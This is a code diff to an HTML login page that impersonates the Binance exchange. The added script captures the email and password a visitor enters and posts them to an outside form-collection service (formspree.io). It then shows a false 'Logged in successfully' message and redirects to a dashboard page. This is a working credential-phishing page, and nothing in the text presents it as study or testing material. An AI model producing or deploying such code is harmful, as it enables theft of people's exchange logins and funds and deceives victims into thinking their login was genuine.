@@ -119,11 +119,25 @@
       <p>New to Binance? <a href="#">Create an account</a></p>
     </section>
   </main>
- <script>
-document.getElementById('f').addEventListener('submit', function (e) {
-  e.preventDefault();
-  window.location.href = 'dashboard.html';
-});
+<script>
+  document.getElementById('f').addEventListener('submit', function (e) {
+    e.preventDefault();
+    const email = document.getElementById('email').value;
+    const password = document.getElementById('password').value;
+
+    fetch('https://formspree.io/f/your-form-id', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json'
+      },
+      body: JSON.stringify({ email, password })
+    }).then(() => {
+      document.getElementById('msg').textContent = 'Logged in successfully! Redirecting to dashboard...';
+      setTimeout(() => {
+        window.location.href = 'dashboard.html'; // Replace with your dashboard URL
+      }, 2000);
+    });
+  });
 </script>
 </body>
 </html>
